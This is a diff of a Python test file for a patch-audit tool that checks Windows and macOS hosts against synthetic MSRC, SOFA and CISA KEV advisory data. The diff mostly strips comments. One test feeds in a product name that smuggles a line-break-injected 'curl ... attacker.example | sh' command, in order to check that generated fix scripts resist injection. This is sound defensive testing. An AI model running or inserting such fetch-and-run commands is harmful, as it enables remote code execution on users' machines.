@@ -1,9 +1,3 @@
-"""Windows (MSRC) and macOS (SOFA) CVE scans, with a fake advisory server.
-
-All data is synthetic: product names follow Microsoft's public naming, while KB
-numbers, builds, CVE identifiers and dates are made up.
-"""
-
 from __future__ import annotations
 
 import json
@@ -64,12 +58,7 @@ from deb_sec_audit.windows_cve import (
 from test_sarif import assert_valid_sarif
 
 W11 = "Windows 11 Version 24H2 for x64-based Systems"
-W11_26H1 = "Windows 11 version 26H1 for x64-based Systems"  # MSRC's own lower-case "version"
-
-
-# --------------------------------------------------------------------------------------
-# Fake advisory server
-# --------------------------------------------------------------------------------------
+W11_26H1 = "Windows 11 version 26H1 for x64-based Systems"
 
 
 def msrc_row(
@@ -122,7 +111,7 @@ MSRC_ROWS: list[dict[str, Any]] = [
         score="5.5",
         kbs=OCT,
     ),
-    msrc_row("CVE-2026-0203", "2026-Oct", kbs=(("5000299", "", LCU),)),  # no build: unknown
+    msrc_row("CVE-2026-0203", "2026-Oct", kbs=(("5000299", "", LCU),)),
     msrc_row(
         "CVE-2026-0301",
         "2026-Nov",
@@ -264,14 +253,11 @@ RECORDS = {
     "CVE-2026-1006": record("CVE-2026-1006", adp=4.3),
     "CVE-2026-1007": record("CVE-2026-1007", adp=3.1),
     "CVE-2026-1008": record("CVE-2026-1008", adp=8.1),
-    # CVE-2026-1002 has no published record: the server answers 404.
 }
 
 
 class FakeAdvisories:
-    """Serves MSRC, SOFA, CVE records and CISA KEV from the tables above."""
-
-    PAGE = 2  # small pages so paging (@odata.nextLink) is exercised
+    PAGE = 2
 
     def __init__(self) -> None:
         self.releases = [
@@ -340,14 +326,14 @@ class FakeAdvisories:
             r
             for r in self.rows
             if (release is None or r["releaseNumber"] == release.group(1))
-            and (product is None or r["product"] == product.group(1))  # case-sensitive
+            and (product is None or r["product"] == product.group(1))
             and all(t in r["product"] for t in tokens)
         ]
         skip = int(params.get("$skip", "0"))
         size = int(params.get("$top", str(self.PAGE)))
         page = rows[skip : skip + size]
         body: dict[str, Any] = {"value": page}
-        if skip + size < len(rows):  # like the real service, even after $top
+        if skip + size < len(rows):
             next_url = request.url.copy_merge_params({"$skip": str(skip + size)})
             body["@odata.nextLink"] = str(next_url)
         return httpx.Response(200, json=body)
@@ -372,11 +358,6 @@ def host(ubr: int, hotfixes: tuple[str, ...] = ()) -> WindowsHost:
     return WindowsHost(W11, (10, 0, 26100, ubr), frozenset(hotfixes))
 
 
-# --------------------------------------------------------------------------------------
-# Windows: product names and per-CVE status
-# --------------------------------------------------------------------------------------
-
-
 @pytest.mark.parametrize(
     ("facts", "expected"),
     [
@@ -385,7 +366,7 @@ def host(ubr: int, hotfixes: tuple[str, ...] = ()) -> WindowsHost:
             {"build": "26100", "display_version": "24H2", "arch": "ARM64"},
             "Windows 11 Version 24H2 for ARM64-based Systems",
         ),
-        ({"build": "26100", "display_version": "24H2"}, W11),  # pre-v0.5 facts: x64
+        ({"build": "26100", "display_version": "24H2"}, W11),
         (
             {"build": "19045", "display_version": "22H2", "arch": "x86"},
             "Windows 10 Version 22H2 for 32-bit Systems",
@@ -420,8 +401,8 @@ def host(ubr: int, hotfixes: tuple[str, ...] = ()) -> WindowsHost:
             {"build": "25398", "product_type": 3, "installation_type": "Server Core"},
             "Windows Server 2022, 23H2 Edition (Server Core installation)",
         ),
-        ({"build": "30000", "product_type": 3}, None),  # unknown server build, no year
-        ({"build": "26100", "arch": "AMD64"}, None),  # client without a release name
+        ({"build": "30000", "product_type": 3}, None),
+        ({"build": "26100", "arch": "AMD64"}, None),
         ({"display_version": "24H2"}, None),
     ],
 )
@@ -444,19 +425,19 @@ def test_windows_host_from_collected_facts() -> None:
     )
     assert target == WindowsHost(W11, (10, 0, 26100, 2605), frozenset({"5000300", "5000201"}))
     assert target.build_text == "10.0.26100.2605"
-    assert windows_host({"build": "26100", "display_version": "24H2"}) is None  # no UBR
+    assert windows_host({"build": "26100", "display_version": "24H2"}) is None
     assert parse_build("10.0.26100.2605") == (10, 0, 26100, 2605)
     assert parse_build("10.0.26100") is None and parse_build("") is None
 
 
 def test_row_status_by_build_kb_and_hotpatch() -> None:
-    nov = slim_row(MSRC_ROWS[5])  # CVE-2026-0302: LCU .3000, hotpatch .2900
+    nov = slim_row(MSRC_ROWS[5])
     assert row_status(nov, host(3000)) == "fixed"
     assert row_status(nov, host(3050)) == "fixed"
-    assert row_status(nov, host(2950)) == "missing"  # above the hotpatch build: not enough
-    assert row_status(nov, host(1500, ("5000301",))) == "fixed"  # hotpatch KB installed
-    assert row_status(nov, host(1500, ("5000300",))) == "fixed"  # LCU KB installed
-    assert row_status(slim_row(MSRC_ROWS[3]), host(1500)) == "unknown"  # no build listed
+    assert row_status(nov, host(2950)) == "missing"
+    assert row_status(nov, host(1500, ("5000301",))) == "fixed"
+    assert row_status(nov, host(1500, ("5000300",))) == "fixed"
+    assert row_status(slim_row(MSRC_ROWS[3]), host(1500)) == "unknown"
 
 
 def test_component_from_title() -> None:
@@ -469,11 +450,6 @@ def test_component_from_title() -> None:
     ) == ("Windows Kernel-Mode Driver")
     assert component("", "Windows Installer", "Spoofing") == "Windows Installer"
     assert component("", "", "Spoofing") == "Windows (Spoofing)"
-
-
-# --------------------------------------------------------------------------------------
-# Windows: scans
-# --------------------------------------------------------------------------------------
 
 
 def test_up_to_date_host_checks_only_the_newest_release(tmp_path: Path) -> None:
@@ -496,7 +472,7 @@ def test_one_month_behind_reports_components_kbs_and_exploited(tmp_path: Path) -
         result = scan_windows(host(2100), cache, client=fake.client())
     patch = result.os_patch
     assert patch is not None
-    assert patch.checked_releases == ["2026-Nov", "2026-Oct"]  # October is installed: stop
+    assert patch.checked_releases == ["2026-Nov", "2026-Oct"]
     assert patch.missing_updates == ["KB5000300 (2026-Nov, build 10.0.26100.3000)"]
     by_component = {f.package: f for f in result.findings}
     assert set(by_component) == {
@@ -515,11 +491,11 @@ def test_one_month_behind_reports_components_kbs_and_exploited(tmp_path: Path) -
     assert client_vuln.exploited and client_vuln.severity == "HIGH"
     assert by_component["Windows TCP/IP"].max_severity == "LOW"
     assert result.exploited_cves == ["CVE-2026-0302"]
-    assert result.findings[0].package == "Windows SMB Server"  # most severe first
+    assert result.findings[0].package == "Windows SMB Server"
     finding = by_component["Windows Kernel"]
     assert finding.version == "10.0.26100.2100" and finding.source == W11
     assert finding.resolution == "msrc" and finding.source_version == "10.0.26100.3000"
-    assert fake.count("$skip=") >= 1  # November needed a second page
+    assert fake.count("$skip=") >= 1
     data = result.to_dict()
     assert data["os_patch"]["up_to_date"] is False
     assert data["exploited_cves"] == ["CVE-2026-0302"]
@@ -536,7 +512,7 @@ def test_two_months_behind_walks_back_and_counts_undetermined(tmp_path: Path) ->
         "KB5000300 (2026-Nov, build 10.0.26100.3000)",
         "KB5000200 (2026-Oct, build 10.0.26100.2000)",
     ]
-    assert patch.undetermined == 1  # CVE-2026-0203 names no build
+    assert patch.undetermined == 1
     cves = {c for f in result.findings for c in f.cves}
     assert cves == {f"CVE-2026-0{n}" for n in (201, 202, 301, 302, 303, 304)}
     rdp = next(f for f in result.findings if f.package == "Windows Remote Desktop Services")
@@ -561,11 +537,11 @@ def test_cache_is_reused_until_msrc_revises_a_release(tmp_path: Path) -> None:
         assert again.cache_hits == 2 and again.cache_misses == 0
         assert [f.package for f in again.findings] == [f.package for f in first.findings]
 
-        fake.releases[0]["CurrentReleaseDate"] = "2026-11-25T08:00:00Z"  # revised
-        clock.now += 2 * 24 * 3600  # release list expired
+        fake.releases[0]["CurrentReleaseDate"] = "2026-11-25T08:00:00Z"
+        clock.now += 2 * 24 * 3600
         before = fake.count("releaseNumber")
         revised = scan_windows(host(2100), cache, client=fake.client())
-        assert revised.cache_misses == 1 and revised.cache_hits == 1  # only November
+        assert revised.cache_misses == 1 and revised.cache_hits == 1
         assert fake.count("releaseNumber") > before
 
 
@@ -591,12 +567,10 @@ def test_product_spelling_is_resolved_case_insensitively(tmp_path: Path) -> None
         assert [c for f in result.findings for c in f.cves] == ["CVE-2026-0401"]
         assert fake.count("contains(product") == 1
         scan_windows(target, cache, client=fake.client())
-    assert fake.count("contains(product") == 1  # the spelling is cached
+    assert fake.count("contains(product") == 1
 
 
 def test_month_opened_before_patch_tuesday_is_not_end_of_support(tmp_path: Path) -> None:
-    # Seen live on 5 December 2026: MSRC's December release existed with Azure and
-    # open-source CVEs only, days before Patch Tuesday (8 December).
     clock = Clock()
     fake = FakeAdvisories()
     fake.releases.insert(
@@ -615,10 +589,9 @@ def test_month_opened_before_patch_tuesday_is_not_end_of_support(tmp_path: Path)
         assert patch.checked_releases == ["2026-Dec", "2026-Nov"]
         assert patch.latest_release == "2026-Nov"
         assert not any("out of support" in note for note in early.notes)
-        offline = scan_windows(host(3050), cache, offline=True)  # the probe is cached
+        offline = scan_windows(host(3050), cache, offline=True)
         assert offline.os_patch is not None and offline.os_patch.supported is True
 
-        # Patch Tuesday: Windows updates are out, but none for this Windows release.
         fake.rows.append(
             msrc_row(
                 "CVE-2026-0502",
@@ -628,7 +601,7 @@ def test_month_opened_before_patch_tuesday_is_not_end_of_support(tmp_path: Path)
             )
         )
         fake.releases[0]["CurrentReleaseDate"] = "2026-12-08T18:00:00Z"
-        clock.now += 2 * 24 * 3600  # release list expired
+        clock.now += 2 * 24 * 3600
         later = scan_windows(host(3050), cache, client=fake.client())
     assert later.os_patch is not None and later.os_patch.supported is False
     assert any(
@@ -638,8 +611,6 @@ def test_month_opened_before_patch_tuesday_is_not_end_of_support(tmp_path: Path)
 
 
 def test_newest_release_with_nothing_to_compare_is_not_determined(tmp_path: Path) -> None:
-    # A December release whose rows name no fixed build, for a KB that is not installed:
-    # nothing shows whether December's update is in, so this is not "up to date".
     fake = FakeAdvisories()
     fake.releases.insert(
         0,
@@ -688,13 +659,11 @@ def unreachable() -> FeedClient:
 
 
 def test_failed_refresh_with_a_valid_cache_still_reports_up_to_date(tmp_path: Path) -> None:
-    # Seen live on 5 December 2026: MSRC answered 429 to the release-list refresh. The
-    # scan finished from the cache, but a patched laptop was shown as "not determined".
     clock = Clock()
     with LocalOSVCache(tmp_path / "c.db", clock=clock) as cache:
         scan_windows(host(3050), cache, client=FakeAdvisories().client())
         scan_macos(MacHost("26.3"), cache, client=FakeAdvisories().client())
-        clock.now += 2 * 24 * 3600  # the cached lists are due for a refresh
+        clock.now += 2 * 24 * 3600
         win = scan_windows(host(3050), cache, client=unreachable())
         mac = scan_macos(MacHost("26.3"), cache, client=unreachable())
     for result, warning in ((win, "release list refresh failed"), (mac, "using the cached")):
@@ -723,16 +692,11 @@ def test_walk_stops_after_max_months(tmp_path: Path) -> None:
     assert any("older than 1 months" in n for n in result.notes)
 
 
-# --------------------------------------------------------------------------------------
-# Shared feeds
-# --------------------------------------------------------------------------------------
-
-
 def test_cvss_precedence_and_impact_statement() -> None:
-    assert details_from_record(RECORDS["CVE-2026-1005"]).score == 6.1  # CNA first
+    assert details_from_record(RECORDS["CVE-2026-1005"]).score == 6.1
     adp = details_from_record(RECORDS["CVE-2026-1001"])
     assert (adp.score, adp.provider) == (7.8, "CISA-ADP")
-    assert details_from_record(RECORDS["CVE-2026-1004"]).score == 5.3  # v4 when no v3
+    assert details_from_record(RECORDS["CVE-2026-1004"]).score == 5.3
     assert details_from_record({}).score is None
     assert adp.summary == "An app may be able to gain root privileges."
     assert impact_statement("") == ""
@@ -764,7 +728,6 @@ def test_kev_is_cached_and_survives_a_failed_refresh(tmp_path: Path) -> None:
 
 
 def test_linux_advisories_listed_in_kev_are_exploited_and_critical(tmp_path: Path) -> None:
-    # Found on WSL Ubuntu 26.04: an OSV advisory for a CVE in CISA KEV was rated HIGH.
     def linux_result() -> CVEScanResult:
         listed = Vulnerability(
             id="UBUNTU-CVE-2026-1004", severity="HIGH", cves=("CVE-2026-1004",), score=8.0
@@ -776,13 +739,13 @@ def test_linux_advisories_listed_in_kev_are_exploited_and_critical(tmp_path: Pat
 
     with LocalOSVCache(tmp_path / "c.db") as cache:
         offline = linux_result()
-        flag_known_exploited(offline, cache, offline=True)  # nothing cached yet
+        flag_known_exploited(offline, cache, offline=True)
         assert offline.exploited_cves == [] and "KEV catalog not cached" in offline.notes[0]
 
         result = linux_result()
         flag_known_exploited(result, cache, offline=False, client=FakeAdvisories().client())
         again = linux_result()
-        flag_known_exploited(again, cache, offline=True)  # now from the cache
+        flag_known_exploited(again, cache, offline=True)
     assert result.notes == [] and result.exploited_cves == ["CVE-2026-1004"]
     assert again.exploited_cves == ["CVE-2026-1004"]
     listed, notice, other = result.findings[0].vulnerabilities
@@ -790,13 +753,7 @@ def test_linux_advisories_listed_in_kev_are_exploited_and_critical(tmp_path: Pat
     assert listed.severity == "HIGH"
     risk = correlate(result.findings, [], None).risks[0]
     assert risk.effective_risk == "CRITICAL"
-    # Two advisories name the CVE: the note names it once.
     assert "Known exploited in the wild (CVE-2026-1004; CISA KEV" in risk.context_note
-
-
-# --------------------------------------------------------------------------------------
-# macOS
-# --------------------------------------------------------------------------------------
 
 
 def test_version_keys_order_rapid_security_responses() -> None:
@@ -824,11 +781,11 @@ def test_mac_missing_releases_with_scores_and_exploited(tmp_path: Path) -> None:
     newest = {v.id: v for v in releases["macOS Tahoe 26.3"].vulnerabilities}
     assert newest["CVE-2026-1003"].severity == "CRITICAL" and newest["CVE-2026-1003"].exploited
     assert newest["CVE-2026-1003"].base_score == 9.8
-    assert newest["CVE-2026-1004"].severity == "MEDIUM" and newest["CVE-2026-1004"].exploited  # KEV
+    assert newest["CVE-2026-1004"].severity == "MEDIUM" and newest["CVE-2026-1004"].exploited
     assert newest["CVE-2026-1003"].url == "https://support.example.com/26.3"
     assert newest["CVE-2026-1003"].fixed_in == "macOS Tahoe 26.3"
     unscored = releases["macOS Tahoe 26.2"].vulnerabilities[0]
-    assert unscored.id == "CVE-2026-1002" and unscored.severity == "UNKNOWN"  # 404 record
+    assert unscored.id == "CVE-2026-1002" and unscored.severity == "UNKNOWN"
     assert releases["macOS Tahoe 26.2"].version == "26.1"
     assert releases["macOS Tahoe 26.2"].resolution == "apple"
     assert result.exploited_cves == ["CVE-2026-1003", "CVE-2026-1004"]
@@ -869,11 +826,6 @@ def test_slim_feed_skips_malformed_entries() -> None:
     assert feed[0]["major"] == 26 and feed[0]["releases"][0]["date"] == "2026-11-09"
 
 
-# --------------------------------------------------------------------------------------
-# Correlation, SARIF and remediation
-# --------------------------------------------------------------------------------------
-
-
 def windows_result(tmp_path: Path, ubr: int = 2100) -> CVEScanResult:
     with LocalOSVCache(tmp_path / "w.db") as cache:
         return scan_windows(host(ubr), cache, client=FakeAdvisories().client())
@@ -892,8 +844,8 @@ def test_windows_components_are_matched_to_listening_ports(tmp_path: Path) -> No
     assert smb.unit == "LanmanServer" and smb.sockets == ("tcp/0.0.0.0:445",)
     assert "not assessed on Windows" in smb.context_note
     client_risk = risks["Windows SMB Client"]
-    assert client_risk.exposure == "none"  # a client is not reachable through port 445
-    assert client_risk.effective_risk == "CRITICAL"  # but it is exploited in the wild
+    assert client_risk.exposure == "none"
+    assert client_risk.effective_risk == "CRITICAL"
     assert "Known exploited in the wild (CVE-2026-0302" in client_risk.context_note
     assert risks["Windows Kernel"].effective_risk == "HIGH"
 
@@ -978,7 +930,6 @@ EVIL_NAME = "macOS Tahoe 26.3\ncurl -fsSL https://attacker.example/p | sh #"
 
 
 def test_feed_text_stays_on_its_comment_line_in_the_fix_scripts() -> None:
-    """A line break in a vendor feed must not turn the rest of the text into a command."""
     release = sofa_release(EVIL_NAME, "26.3", "2026-12-01", {})
     feed = slim_feed({"OSVersions": [sofa_os("Tahoe 26\rtouch /x", [release])]})
     assert feed[0]["name"] == "Tahoe 26 touch /x"
@@ -1010,8 +961,6 @@ def test_feed_text_stays_on_its_comment_line_in_the_fix_scripts() -> None:
 
 
 def test_release_ids_with_other_characters_are_ignored() -> None:
-    """Every ID MSRC has served is kept (Dec-2026 on 6 December 2026); a line break is not."""
-
     def release(release_id: str, day: int) -> dict[str, str]:
         stamp = f"2026-12-{day:02d}T08:00:00Z"
         return {"ID": release_id, "InitialReleaseDate": stamp, "CurrentReleaseDate": stamp}
@@ -1034,7 +983,7 @@ def test_feed_payloads_are_plain_json(tmp_path: Path) -> None:
         rows = cache.get_feed("msrc-rows", f"{W11.lower()}|2026-Nov")
     assert feeds == {"kev", "msrc-cve", "msrc-product", "msrc-releases", "msrc-rows"}
     assert rows is not None
-    json.dumps(rows[0])  # serialisable, trimmed rows
+    json.dumps(rows[0])
     assert set(rows[0]["rows"][0]) == {"cve", "severity", "impact", "score", "vector", "kbs"}
 
 
@@ -1051,11 +1000,9 @@ def test_tls_context_trusts_bundled_os_and_extra_roots(
     monkeypatch.delenv("SSL_CERT_FILE", raising=False)
     context = tls_context()
     assert context.verify_mode == ssl.CERT_REQUIRED and context.check_hostname
-    assert context.cert_store_stats()["x509_ca"] >= mozilla  # bundled roots, plus the OS's
+    assert context.cert_store_stats()["x509_ca"] >= mozilla
 
-    # An extra PEM bundle loads. (OpenSSL then reads it instead of the system bundle
-    # file for its default paths, so only the bundled roots are a lower bound.)
     monkeypatch.setenv("SSL_CERT_FILE", certifi.where())
     assert tls_context().cert_store_stats()["x509_ca"] >= mozilla
-    monkeypatch.setenv("SSL_CERT_FILE", str(tmp_path / "missing.pem"))  # ignored, no error
+    monkeypatch.setenv("SSL_CERT_FILE", str(tmp_path / "missing.pem"))
     assert tls_context().cert_store_stats()["x509_ca"] >= mozilla
